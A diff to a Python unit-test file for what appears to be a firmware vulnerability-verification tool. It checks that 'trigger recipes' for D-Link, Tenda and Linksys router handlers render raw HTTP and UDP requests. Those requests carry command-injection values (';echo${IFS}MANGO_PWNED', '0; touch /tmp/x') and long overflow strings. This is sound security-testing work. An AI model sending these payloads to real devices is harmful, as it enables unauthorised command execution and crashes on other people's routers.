@@ -9,6 +9,7 @@ class TestDynamicTriggerRecipes(unittest.TestCase):
         recipes = trigger_recipes.load_recipes()
         self.assertEqual(trigger_recipes.validate_recipes(recipes), [])
         self.assertEqual(len(recipes), 28)
+        self.assertTrue(all(r.get("request", {}).get("executable") for r in recipes))
         for handler in ("soapcgi_main", "genacgi_main", "scandir_main", "ssdpcgi_main",
                         "formGetSysToolDDNS", "sub_41B470", "setup.stopBlinkingNodeLed",
                         "formExpandDlnaFile", "formWifiWpsOOB", "fromAdvSetLanip",
@@ -40,11 +41,88 @@ class TestDynamicTriggerRecipes(unittest.TestCase):
             recipes, {"function": "formWifiWpsOOB", "source_param": "index",
                       "chain_index": 3})
         self.assertEqual(oob["id"], "tenda-ac18-formwifiwpsoob-index-sprintf")
+        wps = trigger_recipes.select_recipe_for_queue(
+            recipes, {"function": "formWifiWpsStart", "source_param": "index",
+                      "chain_index": 0})
+        self.assertEqual(wps["id"], "tenda-ac18-wps-duplicate-route-hook")
+        self.assertIn("hooks/tenda-ac18-wps-start-route.json",
+                      wps["request"]["requires_hooks"])
         # Hint-only recipes (no executable request) must not be auto-executed.
         hint_only = trigger_recipes.select_recipe_for_queue(
-            recipes, {"function": "soapcgi_main", "source_param": "service",
-                      "chain_index": 0})
+            [{"id": "hint", "cves": [],
+              "match": {"handler": "hint_handler", "source_param": "x"},
+              "request": {"method": "POST", "target": "/x"},
+              "evidence": {"type": "dynamic_crash"}}],
+            {"function": "hint_handler", "source_param": "x",
+             "chain_index": 0})
         self.assertIsNone(hint_only)
+
+    def test_soap_gena_chain_mapping_and_raw_http_expansion(self):
+        recipes = trigger_recipes.load_recipes()
+        cases = [
+            ({"function": "soapcgi_main", "source_param": "REQUEST_URI",
+              "chain_index": 4, "sink": "system"}, "dir816l-206-soap-service-cmd"),
+            ({"function": "soapcgi_main", "source_param": "REQUEST_URI",
+              "chain_index": 0, "sink": "sprintf"}, "dir816l-206-soapaction-overflow"),
+            ({"function": "genacgi_main", "source_param": "REQUEST_URI",
+              "chain_index": 1, "sink": "sprintf"}, "dir816l-206-gena-service-overflow"),
+            ({"function": "genacgi_main", "source_param": "REQUEST_URI",
+              "chain_index": 0, "sink": "sprintf"}, "dir816l-206-gena-callback-cmd"),
+        ]
+        selected = []
+        for item, rid in cases:
+            recipe = trigger_recipes.select_recipe_for_queue(recipes, item)
+            self.assertEqual(recipe["id"], rid)
+            selected.append(recipe)
+        service_req = trigger_recipes.raw_http_requests(
+            selected[0], cases[0][0], host="192.168.0.1", port=80)[0]
+        self.assertEqual(service_req["method"], "POST")
+        self.assertIn("service=;echo${IFS}MANGO_PWNED", service_req["path"])
+        self.assertEqual(service_req["port"], 49152)
+        self.assertIn("Envelope", service_req["body"])
+        gena_req = trigger_recipes.raw_http_requests(
+            selected[2], cases[2][0], host="192.168.0.1", port=80)[0]
+        self.assertEqual(gena_req["method"], "UNSUBSCRIBE")
+        self.assertIn("A" * 600, gena_req["path"])
+        self.assertEqual(gena_req["headers"]["SID"], "abc")
+
+    def test_raw_http_expands_multipart_boundary_and_recomputes_length(self):
+        recipes = trigger_recipes.load_recipes()
+        item = {"function": "_read_multipart_form_data", "source_param": "CONTENT_TYPE",
+                "chain_index": 0, "sink": "strcpy"}
+        recipe = trigger_recipes.select_recipe_for_queue(recipes, item)
+        self.assertEqual(recipe["id"],
+                         "dlink-dir816l-253-indexcgi-contenttype-boundary")
+        req = trigger_recipes.raw_http_requests(recipe, item, host="192.168.0.1", port=80)[0]
+        self.assertEqual(req["path"], "/index.cgi")
+        self.assertEqual(len(req["headers"]["Content-Type"]),
+                         len("multipart/form-data; boundary=") + 2500)
+        self.assertEqual(req["headers"]["Content-Length"], "0")
+
+    def test_ssdp_recipe_generates_raw_udp_msearch(self):
+        recipes = trigger_recipes.load_recipes()
+        item = {"function": "ssdpcgi_main", "source_param": "REMOTE_ADDR",
+                "chain_index": 0, "sink": "system"}
+        recipe = trigger_recipes.select_recipe_for_queue(recipes, item)
+        self.assertEqual(recipe["id"], "dir816l-206-ssdp-httpst-cmd")
+        request = trigger_recipes.raw_udp_requests(recipe, item)[0]
+        self.assertEqual(request["protocol"], "udp")
+        self.assertEqual(request["host"], "239.255.255.250")
+        self.assertEqual(request["port"], 1900)
+        self.assertTrue(request["udp_payload"].startswith("M-SEARCH * HTTP/1.1\r\n"))
+        self.assertIn("ST: uuid:;echo${IFS}SSDP_PWNED>", request["udp_payload"])
+
+    def test_lua_recipe_renders_safe_lua_literal_and_header(self):
+        recipes = trigger_recipes.load_recipes()
+        item = {"function": "setup.stopBlinkingNodeLed",
+                "source_param": "delayTimer"}
+        recipe = trigger_recipes.select_recipe_for_queue(recipes, item)
+        self.assertEqual(recipe["id"], "linksys-ln1400-lua-delaytimer")
+        from mango.dynamic import lua_runner
+        script = lua_runner.render_script(recipe, "0; touch /tmp/x")
+        self.assertIn("local setup = require('setup')", script)
+        self.assertIn('delayTimer="0; touch /tmp/x"', script)
+        self.assertIn("pcall", script)
 
     def test_missing_handler_or_evidence_is_rejected(self):
         issues = trigger_recipes.validate_recipes([
